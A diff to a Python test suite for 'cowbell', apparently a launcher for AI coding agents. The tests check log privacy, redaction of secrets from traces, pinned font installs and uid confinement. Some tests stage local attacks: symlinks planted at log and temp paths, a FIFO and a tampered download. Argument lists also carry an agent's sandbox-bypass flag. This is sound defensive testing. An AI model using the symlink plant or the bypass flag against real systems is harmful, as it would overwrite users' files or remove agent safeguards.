@@ -1,3 +1,4 @@
+import ast
 import contextlib
 import hashlib
 import io
@@ -5,8 +6,11 @@ import json
 import os
 import re
 import shutil
+import signal
+import subprocess
 import sys
 import tempfile
+import time
 import tomllib
 import unittest
 from dataclasses import replace
@@ -15,12 +19,16 @@ from pathlib import Path
 from unittest import mock
 
 sys.path.insert(0, str(Path(__file__).resolve().parent.parent))
+# The suite pins Lobe marks so it reads the same with or without the font on this
+# host. GlyphFallback covers the text marks and the detection.
+os.environ["COWBELL_GLYPHS"] = "lobe"
 import cowbell as hm  # noqa: E402
 
 
 def fx(*parts: str) -> str:
-    """A ~-relative fixture path, resolved the way cowbell resolves a cwd."""
-    return os.path.realpath(os.path.join(os.path.expanduser("~"), *parts))
+    """A ~-relative fixture path. Only the home is resolved (as cowbell resolves a cwd's home); the
+    parts are not, so a real symlink on this host (say ~/.local/bin/grok) cannot rename a fixture."""
+    return os.path.join(os.path.realpath(os.path.expanduser("~")), *parts)
 
 
 def _except_ids(text: str, ids: set[str]) -> str:
@@ -74,13 +82,15 @@ def agent(pane, kind, cwd, status="idle", title="", sid="s1"):
 
 _SENTINEL_DIR = None
 _SENTINEL_LOG = None
+_SAVED_DEBUG = None
 
 
 def setUpModule():
     """route every in-process herdr call through a logging stub, so a test that
     forgets to patch the adapter cannot reach the live binary or socket. ZSuiteSeam (which
     sorts last) fails if the stub was ever run."""
-    global _SENTINEL_DIR, _SENTINEL_LOG
+    global _SENTINEL_DIR, _SENTINEL_LOG, _SAVED_DEBUG
+    _SAVED_DEBUG = os.environ.pop("COWBELL_DEBUG", None)
     _SENTINEL_DIR = tempfile.TemporaryDirectory()
     base = Path(_SENTINEL_DIR.name)
     stub = base / "herdr"
@@ -92,8 +102,17 @@ def setUpModule():
 
 
 def tearDownModule():
+    if _SAVED_DEBUG is not None:
+        os.environ["COWBELL_DEBUG"] = _SAVED_DEBUG
     if _SENTINEL_DIR:
         _SENTINEL_DIR.cleanup()
+
+
+def _disarm_herdr_breaker():
+    """_HERDR_DOWN_UNTIL is a module global: a timeout tripped in one test must
+    never skip a later test's herdr calls. Classes that drive the real hm.herdr
+    run this in setUp and register it again as a cleanup."""
+    hm._HERDR_DOWN_UNTIL = 0.0
 
 
 class Scope(unittest.TestCase):
@@ -604,6 +623,8 @@ class Paths(unittest.TestCase):
                     "HERDR_PLUGIN_ROOT": str(self.seed_root)}
         self.saved = {k: os.environ.get(k) for k in self.env}
         os.environ.update(self.env)
+        hm._TIGHTEN_WARNED.clear()
+        self.addCleanup(hm._TIGHTEN_WARNED.clear)
 
     def tearDown(self):
         for k, v in self.saved.items():
@@ -628,6 +649,14 @@ class Paths(unittest.TestCase):
         self.assertEqual(p.read_text(), (self.seed_root / "harnesses.toml").read_text())
         self.assertEqual(hm.load_roster(), [])
         self.assertFalse((self.cfg / ".migrated_from").exists())
+
+    def test_empty_config_dir_materializes_the_seed(self):
+        self.assertFalse((self.cfg / "harnesses.toml").exists())
+        p = hm.catalog_path()
+        self.assertEqual(p, self.cfg / "harnesses.toml")
+        self.assertNotEqual(p, hm.seed_path())                       # a copy, never the seed read in place
+        self.assertTrue(p.is_file())
+        self.assertEqual(p.read_bytes(), hm.seed_path().read_bytes())
 
     def test_migrates_byte_faithful_once(self):
         catalog, rows = self.legacy()
@@ -658,8 +687,13 @@ class Paths(unittest.TestCase):
 
     def test_missing_seed_and_legacy_means_no_catalog(self):
         (self.seed_root / "harnesses.toml").unlink()
-        with self.assertRaises(SystemExit):
-            hm.load_catalog()
+        saved = sys.prefix
+        sys.prefix = str(Path(self.tmp.name) / "no-such-prefix")
+        try:
+            with self.assertRaises(SystemExit):
+                hm.load_catalog()
+        finally:
+            sys.prefix = saved
 
     def test_xdg_homes_when_no_override(self):
         for k in ("COWBELL_CONFIG_DIR", "COWBELL_STATE_DIR"):
@@ -671,6 +705,18 @@ class Paths(unittest.TestCase):
             self.assertEqual(hm.state_dir(), base / "xs" / "cowbell")
         finally:
             os.environ.pop("XDG_CONFIG_HOME"); os.environ.pop("XDG_STATE_HOME")
+
+    def test_env_dir_the_user_cannot_chmod_warns_instead_of_dying(self):
+        # COWBELL_STATE_DIR naming a dir the user cannot chmod must warn, not traceback.
+        self.state.mkdir(parents=True)
+        os.chmod(self.state, 0o755)
+        err = io.StringIO()
+        with mock.patch("cowbell.os.chmod", side_effect=PermissionError(13, "Permission denied")), \
+             contextlib.redirect_stderr(err):
+            self.assertEqual(hm.state_dir(), self.state)
+            self.assertEqual(hm.load_roster(), [])          # the command path still works
+        self.assertIn(f"cowbell: could not tighten {self.state} to 0700:", err.getvalue())
+        self.assertEqual(1, err.getvalue().count("could not tighten"))  # once per process, not per frame
 
     def test_seed_names_droid_and_devin(self):
         import tomllib
@@ -1333,6 +1379,53 @@ class Standalone(unittest.TestCase):
         self.assertFalse(hm.in_herdr_pane({"TERM": "xterm"}))
 
 
+class GlyphFallback(unittest.TestCase):
+    """No icon font: one ASCII letter per kind, never a box. The font installs pinned."""
+
+    def setUp(self):
+        self.tmp = Path(tempfile.mkdtemp())
+        self.addCleanup(shutil.rmtree, self.tmp)
+        patches = [
+            mock.patch.dict(os.environ, {"COWBELL_GLYPHS": ""}),
+            mock.patch.object(hm, "_GLYPH_MODE", None),
+            mock.patch.object(hm, "font_dirs", lambda: [self.tmp / "fonts"]),
+        ]
+        for p in patches:
+            p.start(); self.addCleanup(p.stop)
+
+    def test_text_marks_without_the_font(self):
+        self.assertIsNone(hm.lobe_font_path())
+        self.assertEqual(hm.glyph_mode(), "text")
+        self.assertEqual(hm.glyph_for("claude"), "C")
+        self.assertEqual(hm.glyph_for("grok"), "G")
+        self.assertEqual(hm.glyph_for("droid"), "·")
+        self.assertEqual(set(hm.TEXT_GLYPH), set(hm.LOBE_GLYPH))
+        for ch in hm.TEXT_GLYPH.values():
+            self.assertTrue(ch.isascii() and len(ch) == 1)
+
+    def test_lobe_marks_once_the_font_is_there(self):
+        (self.tmp / "fonts").mkdir()
+        (self.tmp / "fonts" / hm.LOBE_FONT_FILE).write_bytes(b"x")
+        self.assertEqual(hm.glyph_mode(), "lobe")
+        self.assertEqual(hm.glyph_for("claude"), hm.LOBE_GLYPH["claude"])
+
+    def test_env_forces_the_mode(self):
+        with mock.patch.dict(os.environ, {"COWBELL_GLYPHS": "lobe"}):
+            self.assertEqual(hm.glyph_for("codex"), hm.LOBE_GLYPH["codex"])
+        with mock.patch.dict(os.environ, {"COWBELL_GLYPHS": "text"}):
+            self.assertEqual(hm.glyph_for("codex"), "X")
+
+    def test_install_writes_only_the_pinned_bytes(self):
+        good = b"pinned font bytes"
+        with mock.patch.object(hm, "LOBE_FONT_SHA256", hashlib.sha256(good).hexdigest()), \
+                contextlib.redirect_stdout(io.StringIO()), contextlib.redirect_stderr(io.StringIO()):
+            self.assertEqual(hm.cmd_font_install(fetch=lambda url: b"tampered"), 1)
+            self.assertFalse((self.tmp / "fonts" / hm.LOBE_FONT_FILE).exists())
+            self.assertEqual(hm.cmd_font_install(fetch=lambda url: good), 0)
+            self.assertEqual((self.tmp / "fonts" / hm.LOBE_FONT_FILE).read_bytes(), good)
+            self.assertEqual(hm.cmd_font_install(fetch=lambda url: self.fail("refetched")), 0)
+
+
 class SidebarTokens(unittest.TestCase):
     """herdr identity tokens on raise/adopt/state-change only — never a loop."""
 
@@ -1826,6 +1919,254 @@ class Version(unittest.TestCase):
             self.assertRegex(headings[0], rf"^## {re.escape(hm.__version__)}\b")
 
 
+class DebugLog(unittest.TestCase):
+    def setUp(self):
+        self.tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(self.tmp.cleanup)
+        self.log = Path(self.tmp.name) / "debug.log"
+        hm.trace.reset()
+        self.addCleanup(hm.trace.reset)
+        _disarm_herdr_breaker()  # test_herdr_call_is_timed drives the real adapter
+        self.addCleanup(_disarm_herdr_breaker)
+
+    def test_off_writes_nothing(self):
+        env = {k: v for k, v in os.environ.items() if k != "COWBELL_DEBUG"}
+        env["COWBELL_DEBUG_LOG"] = str(self.log)
+        with mock.patch.dict(os.environ, env, clear=True):
+            hm.trace.event("herdr", argv="api snapshot")
+        self.assertFalse(self.log.exists())
+
+    def test_on_appends_a_timed_line_and_keeps_it_private(self):
+        with mock.patch.dict(os.environ, {"COWBELL_DEBUG": "1", "COWBELL_DEBUG_LOG": str(self.log)}):
+            hm.trace.event("frame", ms=12, live=2)
+        text = self.log.read_text()
+        self.assertIn(" frame ", text)
+        self.assertIn("ms=12", text)
+        self.assertIn("live=2", text)
+        self.assertRegex(text, r"\d+\.\d{3}s")
+        self.assertEqual(self.log.stat().st_mode & 0o777, 0o600)
+
+    def test_a_full_log_rotates_once(self):
+        self.log.write_text("x" * 50)
+        with mock.patch.object(hm, "DEBUG_LOG_MAX", 40):
+            with mock.patch.dict(os.environ, {"COWBELL_DEBUG": "1", "COWBELL_DEBUG_LOG": str(self.log)}):
+                hm.trace.event("herdr", argv="pane list")
+        self.assertTrue((self.log.parent / "debug.log.1").is_file())
+        self.assertIn("pane list", self.log.read_text())
+
+    def test_log_is_born_private_not_chmodded_after(self):
+        old = os.umask(0)  # the widest umask: only the open mode can make it 0600
+        self.addCleanup(os.umask, old)
+        with mock.patch.dict(os.environ, {"COWBELL_DEBUG": "1", "COWBELL_DEBUG_LOG": str(self.log)}):
+            with mock.patch("cowbell.os.chmod", side_effect=AssertionError("chmod after open")):
+                hm.trace.event("frame", ms=1)
+        self.assertEqual(self.log.stat().st_mode & 0o777, 0o600)
+
+    def test_a_loose_old_log_is_tightened(self):
+        self.log.write_text("old\n")
+        os.chmod(self.log, 0o644)
+        with mock.patch.dict(os.environ, {"COWBELL_DEBUG": "1", "COWBELL_DEBUG_LOG": str(self.log)}):
+            hm.trace.event("frame", ms=1)
+        self.assertEqual(self.log.stat().st_mode & 0o777, 0o600)
+
+    def test_a_fifo_at_the_log_path_does_not_hang_the_launch(self):
+        os.mkfifo(self.log)
+        with mock.patch.dict(os.environ, {"COWBELL_DEBUG": "1", "COWBELL_DEBUG_LOG": str(self.log)}):
+            hm.trace.event("frame", ms=1)  # ENXIO: tracing goes dead, nothing blocks
+        self.assertTrue(hm.trace._dead)
+
+    def test_argv_secrets_never_reach_the_log(self):
+        key, tok, env, prompt = "sk-canaryAAAA1111", "ghp_canaryBBBB2222", "canaryenvCCCC3333", "canaryprompt DDDD4444"
+        argv = ["/opt/bin/probeagent", "--model", "m1", "--api-key", key, f"--auth-token={tok}",
+                "--append-system-prompt", prompt, f"PROBE_TOKEN={env}", "--", "--api-key", "afterdd5555"]
+        with mock.patch.dict(os.environ, {"COWBELL_DEBUG": "1", "COWBELL_DEBUG_LOG": str(self.log)}):
+            hm.trace.event("exec", cmd=hm.shell_join(hm.redact_argv(argv)))
+            hm.trace.event("herdr", argv=" ".join(hm.redact_argv(["pane", "run", "--token", tok])))
+            hm.trace.event("check", detail=hm.redact_text(f"ok token={key} via https://u:{env}@host/p Bearer {tok}"))
+        text = self.log.read_text()
+        for canary in (key, tok, env, "canaryprompt", "DDDD4444", "afterdd5555"):
+            self.assertNotIn(canary, text)
+        for kept in ("probeagent", "--model", "m1", "--api-key", "--auth-token", "--append-system-prompt",
+                     "PROBE_TOKEN=", "--", "https://", "@host/p", "pane run"):
+            self.assertIn(kept, text)
+        self.assertNotIn("/opt/bin", text)  # basename only
+
+    def test_redact_argv_shape(self):
+        self.assertEqual(hm.redact_argv(["/x/y/agent", "--model", "m", "--password", "p", "-k", "v", "--", "a", "b"]),
+                         ["agent", "--model", "m", "--password", hm.REDACT, "-k", "v", "--", hm.REDACT, hm.REDACT])
+        self.assertEqual(hm.redact_argv(["env", "A_SECRET=1", "true"]), ["env", f"A_SECRET={hm.REDACT}", "true"])
+        self.assertEqual(hm.redact_argv(["agent", "--api-key=zz"]), ["agent", f"--api-key={hm.REDACT}"])
+        self.assertEqual(hm.redact_argv(["agent", "--x", "sk-abcd1234"]), ["agent", "--x", hm.REDACT])
+
+    def test_a_boolean_flag_does_not_eat_the_double_dash(self):
+        # "bypass" holds "pass": it is no secret flag, and `--` after it still ends the options
+        self.assertEqual(
+            hm.redact_argv(["agent", "--dangerously-bypass-approvals-and-sandbox", "--", "plainwordAAAA1"]),
+            ["agent", "--dangerously-bypass-approvals-and-sandbox", "--", hm.REDACT])
+        self.assertEqual(hm.redact_argv(["agent", "--api-key", "--", "plainwordBBBB2"]),
+                         ["agent", "--api-key", "--", hm.REDACT])
+        self.assertEqual(hm.redact_argv(["agent", "--apikey", "zz", "--accessToken=zz", "--system-prompt", "zz"]),
+                         ["agent", "--apikey", hm.REDACT, f"--accessToken={hm.REDACT}", "--system-prompt", hm.REDACT])
+        # free text: a non-secret flag consumes nothing, so the secret flag after it is still masked
+        self.assertEqual(hm.redact_text("run --dangerously-bypass-x --token plainwordCCCC3 now"),
+                         f"run --dangerously-bypass-x --token {hm.REDACT} now")
+        self.assertNotIn("tailDDDD4", hm.redact_text("go --prompt 'It'\"'\"'s a tailDDDD4' done"))
+
+    def test_plural_and_longer_secret_flag_names_still_mask(self):
+        # _SECRET_PART matches whole parts only; plurals and longer forms must not slip through
+        for flag in ("--api-keys", "--tokens", "--secrets", "--passwords", "--passcode", "--authentication"):
+            self.assertEqual(hm.redact_argv(["agent", flag, "plainwordIIII9"]),
+                             ["agent", flag, hm.REDACT], flag)
+        self.assertEqual(hm.redact_argv(["agent", "--dangerously-bypass-approvals-and-sandbox", "plainwordJJJJ8"]),
+                         ["agent", "--dangerously-bypass-approvals-and-sandbox", "plainwordJJJJ8"])
+
+    def test_an_instructions_flag_masks_its_value(self):
+        # a flag that carries a prompt by another name is still a prompt (R3-a)
+        self.assertEqual(hm.redact_argv(["agent", "--instructions", "never-share-KKKK1"]),
+                         ["agent", "--instructions", hm.REDACT])
+
+    def test_redact_launch_masks_the_passthrough_words(self):
+        extra = ["plainwordEEEE5", "--model", "It's tailFFFF6"]
+        cmd = ["/opt/bin/agent", "--effort", "high", *extra, "--name", "seat"]
+        self.assertEqual(hm.redact_launch(cmd, extra),
+                         ["agent", "--effort", "high", hm.REDACT, hm.REDACT, hm.REDACT, "--name", "seat"])
+        self.assertEqual(hm.redact_launch(cmd, []), hm.redact_argv(cmd))
+
+    def _traced(self):
+        return mock.patch.dict(os.environ, {"COWBELL_DEBUG": "1", "COWBELL_DEBUG_LOG": str(self.log)})
+
+    def test_passthrough_words_never_reach_the_exec_spawn_or_raise_events(self):
+        # none of these words has a credential shape or a sensitive name
+        extra = ["plainwordGGGG7", "--model", "It's tailHHHH8 here"]
+        grok = hm.harness_by_id(CAT, "grok")
+        canaries = ("plainwordGGGG7", "tailHHHH8", "It's")
+        with self._traced(), contextlib.redirect_stdout(io.StringIO()):
+            with mock.patch.object(hm, "_here_exe", return_value="/bin/true"), \
+                 mock.patch.object(hm, "_record_here"), \
+                 mock.patch("cowbell.subprocess.Popen", return_value=mock.Mock(pid=4242)):
+                hm.spawn_here(CAT, grok, "t", ROOT, hm.Ctx(cwd=ROOT), extra=extra)
+            with mock.patch.object(hm, "_here_exe", return_value="/bin/true"), \
+                 mock.patch.object(hm, "_record_here"), \
+                 mock.patch.object(hm.os, "chdir"), \
+                 mock.patch.object(hm.os, "getcwd", return_value=hm._expected_cwd(grok, hm.launch_root(CAT, ROOT, grok))), \
+                 mock.patch.object(hm.os, "execv"):
+                hm.exec_here(CAT, grok, "t", ROOT, hm.Ctx(cwd=ROOT), extra=extra)
+        text = self.log.read_text()
+        self.assertIn(" spawn ", text)
+        self.assertIn(" exec ", text)
+        for canary in canaries:
+            self.assertNotIn(canary, text)
+
+    def test_pane_run_trace_hides_words_with_no_credential_shape(self):
+        extra = ["plainwordIIII9", "--model", "It's tailJJJJ0 here"]
+        grok = hm.harness_by_id(CAT, "grok")
+        ok = mock.Mock(returncode=0, stdout="", stderr="")
+        pane = {"pane_id": "w1C:p1", "tab_id": "w1C:t1", "workspace_id": "w1C"}
+        with self._traced(), mock.patch("cowbell.subprocess.run", return_value=ok) as run:
+            with mock.patch.object(hm, "wait_shell"), mock.patch.object(hm, "save_roster"), \
+                 mock.patch.object(hm, "load_roster", return_value=[]), \
+                 mock.patch.object(hm, "report_identity"), mock.patch.object(hm, "mark_harness"):
+                hm.raise_harness(CAT, grok, "t", ROOT, hm.Ctx(cwd=ROOT), extra=extra, reuse_pane=pane)
+        ran = [c.args[0] for c in run.call_args_list if c.args[0][1:3] == ["pane", "run"]]
+        self.assertEqual(len(ran), 1)
+        self.assertIn("plainwordIIII9", ran[0][-1])  # the pane itself still gets the real line
+        text = self.log.read_text()
+        self.assertIn("pane run", text)
+        self.assertIn(" raise ", text)
+        for canary in ("plainwordIIII9", "tailJJJJ0", "It's"):
+            self.assertNotIn(canary, text)
+
+    def test_the_sheet_command_is_not_redacted(self):
+        # redaction is for the trace only: shell_join of the real argv still carries every word
+        argv = ["agent", "--api-key", "sk-real1234"]
+        self.assertIn("sk-real1234", hm.shell_join(argv))
+
+    def test_accept_file_is_born_private_even_over_a_loose_tmp(self):
+        old = os.umask(0)
+        self.addCleanup(os.umask, old)
+        with mock.patch.dict(os.environ, {"COWBELL_STATE_DIR": self.tmp.name}):
+            stale = hm.accept_path().with_suffix(".tmp")
+            stale.write_text("{}")
+            os.chmod(stale, 0o644)
+            row = {"id": "x", "check": ["sh", "-c", "echo PASS x"]}
+            with mock.patch("cowbell.os.chmod", side_effect=AssertionError("chmod after open")):
+                hm.run_check(row)
+            self.assertEqual(hm.accept_path().stat().st_mode & 0o777, 0o600)
+
+    def test_roster_is_born_private(self):
+        old = os.umask(0)
+        self.addCleanup(os.umask, old)
+        with mock.patch.dict(os.environ, {"COWBELL_STATE_DIR": self.tmp.name}):
+            hm.save_roster([{"id": "x", "name": "seat", "cwd": "/w"}])
+            self.assertEqual(hm.roster_path().stat().st_mode & 0o777, 0o600)
+            self.assertEqual(Path(self.tmp.name).stat().st_mode & 0o777, 0o700)
+
+    def test_a_directory_at_the_accept_tmp_is_a_clean_refusal(self):
+        with mock.patch.dict(os.environ, {"COWBELL_STATE_DIR": self.tmp.name}):
+            hm.accept_path().with_suffix(".tmp").mkdir()
+            with self.assertRaises(SystemExit) as cm:
+                hm.run_check({"id": "x", "check": ["sh", "-c", "echo PASS x"]})
+        self.assertIn("accept.tmp", str(cm.exception))
+
+    def test_a_tmp_planted_after_the_unlink_is_never_followed(self):
+        victim = Path(self.tmp.name) / "victim"
+        victim.write_text("keep")
+        with mock.patch.dict(os.environ, {"COWBELL_STATE_DIR": self.tmp.name}):
+            hm.accept_path().with_suffix(".tmp").symlink_to(victim)
+            with mock.patch.object(Path, "unlink"):  # the plant survives the unlink: O_EXCL|O_NOFOLLOW refuses it
+                with self.assertRaises(SystemExit):
+                    hm.run_check({"id": "x", "check": ["sh", "-c", "echo PASS x"]})
+        self.assertEqual(victim.read_text(), "keep")
+
+    def test_a_symlink_at_the_log_path_is_not_followed_or_chmodded(self):
+        victim = Path(self.tmp.name) / "victim.log"
+        victim.write_text("keep\n")
+        os.chmod(victim, 0o644)
+        self.log.symlink_to(victim)
+        with self._traced():
+            hm.trace.event("frame", ms=1)
+        self.assertTrue(hm.trace._dead)
+        self.assertEqual(victim.read_text(), "keep\n")
+        self.assertEqual(victim.stat().st_mode & 0o777, 0o644)
+
+    def test_a_non_regular_log_is_refused_before_any_chmod(self):
+        with mock.patch.dict(os.environ, {"COWBELL_DEBUG": "1", "COWBELL_DEBUG_LOG": os.devnull}):
+            with mock.patch.object(hm.os, "fchmod", side_effect=AssertionError("fchmod on a device")):
+                hm.trace.event("frame", ms=1)  # opens fine, fstat says character device: refused
+        self.assertTrue(hm.trace._dead)
+
+    def test_herdr_call_is_timed(self):
+        ok = mock.Mock(returncode=0, stdout='{"result": {"snapshot": {}}}', stderr="")
+        bad = mock.Mock(returncode=1, stdout="", stderr="nope")
+        with mock.patch.dict(os.environ, {"COWBELL_DEBUG": "1", "COWBELL_DEBUG_LOG": str(self.log)}):
+            with mock.patch("cowbell.subprocess.run", side_effect=[ok, bad]):
+                self.assertEqual(hm.herdr("api", "snapshot"), {"snapshot": {}})
+                with self.assertRaises(hm.HerdrError):
+                    hm.herdr("pane", "list")
+        text = self.log.read_text()
+        self.assertIn("api snapshot", text)
+        self.assertIn("rc=0", text)
+        self.assertIn("pane list", text)
+        self.assertIn("rc=1", text)
+
+    def test_debug_flag_is_not_a_command(self):
+        self.assertEqual(hm.take_debug(["new", "--", "--debug"]), ["new", "--", "--debug"])
+        self.assertFalse(hm.trace.enabled())
+        self.assertEqual(hm.take_debug(["--debug", "picker"]), ["picker"])
+        self.assertTrue(hm.trace.enabled())
+
+    def test_debug_flag_still_prints_the_version(self):
+        buf = io.StringIO()
+        with mock.patch.dict(os.environ, {"COWBELL_DEBUG_LOG": str(self.log)}):
+            os.environ.pop("COWBELL_DEBUG", None)
+            with contextlib.redirect_stdout(buf):
+                self.assertEqual(hm.main(["--debug", "--version"]), 0)
+        self.assertRegex(buf.getvalue(), r"^cowbell \d+\.\d+\.\d+\n$")
+        text = self.log.read_text()
+        self.assertIn(" start ", text)
+        self.assertIn("--version", text)
+
+
 class Flags(unittest.TestCase):
     def test_parse_flags(self):
         opts, pos = hm.parse_flags(["--harness", "claude", "--lane=green", "--yes", "extra", "--", "--raw"])
@@ -2178,7 +2519,7 @@ class LaunchSheet(unittest.TestCase):
                "name_flag": "--name", "tools_allow_flag": "--allowedTools",
                "tools_deny_flag": "--disallowedTools", "effort_flag": ["--effort"],
                "efforts": ["low", "high", "max"], "add_dir_flag": "--add-dir",
-               "unix_user": "guest", "lane": "yellow"}
+               "unix_user": "guest", "nono_profile": "/etc/walls/guest.json", "lane": "yellow"}
         out = hm.harness_preset(src, "reviewer", "Reviewer", "claude-opus-5", "green", "Read", "Bash", "max")
         self.assertEqual({k: out[k] for k in ("id", "title", "lane", "tools_allow", "tools_deny", "effort")},
                          {"id": "reviewer", "title": "Reviewer", "lane": "green", "tools_allow": "Read",
@@ -2195,8 +2536,12 @@ class LaunchSheet(unittest.TestCase):
         b = hm.spec_argv(cat, out, replace(spec, harness="reviewer"))
         self.assertEqual(a, b)
         self.assertIn("--append-system-prompt-file", b)
-        self.assertEqual(hm.spec_command(cat, src, replace(spec, harness="claude"), str(self.root)),
-                         hm.spec_command(cat, out, replace(spec, harness="reviewer"), str(self.root)))
+        which = {"agent-run": "/usr/local/bin/agent-run", "nono": "/usr/bin/nono"}
+        with mock.patch.object(hm, "_wall_file_problem", return_value=""), \
+             mock.patch("pwd.getpwnam", return_value=mock.Mock(pw_uid=4242)), \
+             mock.patch.object(hm.shutil, "which", side_effect=lambda n: which.get(n)):
+            self.assertEqual(hm.spec_command(cat, src, replace(spec, harness="claude"), str(self.root)),
+                             hm.spec_command(cat, out, replace(spec, harness="reviewer"), str(self.root)))
         bare = hm.harness_preset(src, "plain", "Plain", "", "", "", "", "")
         self.assertNotIn("effort", bare)
         self.assertNotIn("lane", bare)
@@ -2633,6 +2978,8 @@ class ExtensionPoints(unittest.TestCase):
 
     def setUp(self):
         self._ext = dict(hm.EXT)
+        _disarm_herdr_breaker()  # a timed-out hm.herdr call below trips the breaker
+        self.addCleanup(_disarm_herdr_breaker)
 
     def tearDown(self):
         hm.EXT.clear(); hm.EXT.update(self._ext)
@@ -2723,6 +3070,8 @@ class SessionHistory(unittest.TestCase):
         (gdir / "chat_history.jsonl").write_text(
             json.dumps({"type": "system", "content": "you are grok"}) + "\n" +
             json.dumps({"type": "user", "content": [{"type": "text", "text": "<user_query>ship it</user_query>"}]}) + "\n")
+        _disarm_herdr_breaker()  # the timeout test below drives the real adapter
+        self.addCleanup(_disarm_herdr_breaker)
 
     def tearDown(self):
         self.tmp.cleanup()
@@ -2747,6 +3096,26 @@ class SessionHistory(unittest.TestCase):
 
     def test_malformed_file_does_not_break_discovery(self):
         self.assertIn("broken", {r["session_id"] for r in self.rows()})
+
+    def test_fifo_session_file_is_a_quiet_miss_not_a_hang(self):
+        os.mkfifo(self.claude_dir / "fifo.jsonl")
+        hit = hm._claude_hit(self.claude_dir / "fifo.jsonl")
+        self.assertEqual(hit["session_id"], "fifo")
+        self.assertEqual(hit["utterance"], "")
+        got = {(r["harness"], r["session_id"]) for r in self.rows()}
+        self.assertIn(("claude", "fifo"), got)            # an empty row, not a blocked scan
+
+    def test_claude_hit_decodes_bad_utf8_in_a_valid_line(self):
+        f = self.claude_dir / "sess-c.jsonl"
+        f.write_bytes(b'{"type": "user", "timestamp": "2026-09-03T10:00:00Z",'
+                      b'"message": {"role": "user", "content": "caf\xff fix"}}\n')
+        self.assertIn("caf", hm._claude_hit(f)["utterance"])
+
+    def test_grok_hit_decodes_bad_utf8_in_a_valid_line(self):
+        gdir = hm.grok_store(self.root, self.home) / "02b"
+        gdir.mkdir(parents=True)
+        (gdir / "chat_history.jsonl").write_bytes(b'{"type": "user", "content": "caf\xff work"}\n')
+        self.assertIn("caf", hm._grok_hit(gdir)["utterance"])
 
     def test_missing_store_is_quiet(self):
         self.assertEqual(hm.discover_sessions(fx("nowhere"), self.cat, home=self.home), [])
@@ -2797,11 +3166,13 @@ class SessionHistory(unittest.TestCase):
 
     def test_other_launch_uid_discovers_through_agent_run(self):
         cat = {**self.cat, "places": {"lobby": {"cwd": self.root, "unix_user": "guest"}}}
-        row = {"session_id": "guest-session", "harness": "grok", "title": "guest work"}
+        row = {"session_id": "guest-session", "harness": "grok", "title": "guest work",
+               "cwd": os.path.realpath(self.root)}
         done = mock.Mock(returncode=0, stdout=json.dumps([row]), stderr="")
         guest_home = os.path.join(self.root, "guest-home")
-        pw = mock.Mock(pw_dir=guest_home, pw_uid=4242)
+        pw = mock.Mock(pw_dir=guest_home, pw_uid=4242, pw_name="guest")
         with mock.patch("pwd.getpwnam", return_value=pw), \
+             mock.patch.object(hm, "_home_ok", return_value=True), \
              mock.patch.object(hm.os, "geteuid", return_value=501), \
              mock.patch.object(hm.shutil, "which", return_value="/usr/local/bin/agent-run"), \
              mock.patch.object(hm.subprocess, "run", return_value=done) as run, \
@@ -2821,6 +3192,35 @@ class SessionHistory(unittest.TestCase):
         with mock.patch("pwd.getpwnam", side_effect=KeyError), self.assertRaises(SystemExit) as error:
             hm.launch_history(cat, self.root)
         self.assertIn("unix_user 'missing' is not on this host", str(error.exception))
+
+    def test_a_timed_out_as_user_lookup_yields_no_history_not_a_traceback(self):
+        cat = {**self.cat, "places": {"lobby": {"cwd": self.root, "unix_user": "guest"}}}
+        guest_home = os.path.join(self.root, "guest-home")
+        pw = mock.Mock(pw_dir=guest_home, pw_uid=4242, pw_name="guest")
+        with mock.patch("pwd.getpwnam", return_value=pw), \
+             mock.patch.object(hm, "_home_ok", return_value=True), \
+             mock.patch.object(hm.os, "geteuid", return_value=501), \
+             mock.patch.object(hm.shutil, "which", return_value="/usr/local/bin/agent-run"), \
+             mock.patch.object(hm.subprocess, "run",
+                               side_effect=hm.subprocess.TimeoutExpired(cmd="x", timeout=15)):
+            self.assertEqual(hm.launch_history(cat, self.root), [])
+
+    def test_a_row_with_no_id_is_skipped_not_a_keyerror(self):
+        # the load tolerates an id-less row (catalog --check names it); launch paths skip it
+        cat = {"harness": [{"kind": "true", "check": ["true"]}]}
+        self.assertEqual(hm.cmd_accept(cat, []), 0)
+        ctx = mock.Mock()
+        with mock.patch.object(hm, "choose", return_value=None):
+            self.assertFalse(hm.wizard(ctx, cat, self.root))
+
+    def test_a_herdr_timeout_marks_the_server_down(self):
+        down = hm.subprocess.TimeoutExpired(cmd="herdr", timeout=5)
+        with mock.patch.object(hm.subprocess, "run", side_effect=down) as run:
+            with self.assertRaises(hm.HerdrError):
+                hm.herdr("pane", "list")
+            with self.assertRaises(hm.HerdrError):
+                hm.herdr("workspace", "list")
+        self.assertEqual(run.call_count, 1)  # the second call never left the process
 
     def test_internal_history_command_emits_metadata_rows(self):
         import subprocess
@@ -3140,84 +3540,67 @@ class CanonicalNames(unittest.TestCase):
 
 
 class UnixConfine(unittest.TestCase):
-    """Place unix_user: drop uid (and optional nono) before exec."""
+    """unix_user: drop uid through agent-run, inside the wall named beside it."""
 
-    def test_no_place_is_passthrough(self):
-        cmd = ["grok", "--foo"]
-        self.assertEqual(hm.unix_confine(CAT, "/tmp", cmd), cmd)
+    def setUp(self):
+        self.tmp = os.path.realpath(tempfile.mkdtemp())
+        self.trust = mock.patch.object(hm, "_wall_file_problem", return_value="")
+        self.trust.start()
 
-    def test_require_uid_without_user_refuses(self):
-        tmp = tempfile.mkdtemp()
-        cat = {**CAT, "places": {"lab": {"cwd": tmp, "require_uid": True}}}
-        with self.assertRaises(SystemExit) as e:
-            hm.unix_confine(cat, tmp, ["bash"])
-        self.assertIn("unix_user", str(e.exception))
+    def tearDown(self):
+        self.trust.stop()
+        shutil.rmtree(self.tmp, ignore_errors=True)
 
-    def test_unknown_uid_refuses(self):
-        tmp = tempfile.mkdtemp()
-        cat = {**CAT, "places": {"lab": {"cwd": tmp, "unix_user": "no-such-agent-uid-xyz"}}}
-        with self.assertRaises(SystemExit) as e:
-            hm.unix_confine(cat, tmp, ["bash"])
-        self.assertIn("not on this host", str(e.exception))
+    def _lab(self, **extra):
+        return {**CAT, "places": {"lab": {"cwd": self.tmp, "unix_user": "lab",
+                                          "nono_profile": "/etc/walls/lab.json", **extra}}}
 
     def _as_user(self, which, euid=0, pw_uid=4242):
-        pw = mock.Mock(pw_uid=pw_uid)
+        pw = mock.Mock(pw_uid=pw_uid, pw_dir="/nonexistent-home", pw_name="lab")
         return (
             mock.patch("pwd.getpwnam", return_value=pw),
             mock.patch.object(hm.os, "geteuid", return_value=euid),
             mock.patch.object(hm.shutil, "which", side_effect=lambda name: which.get(name)),
         )
 
-    def test_agent_run_prefixes_when_present(self):
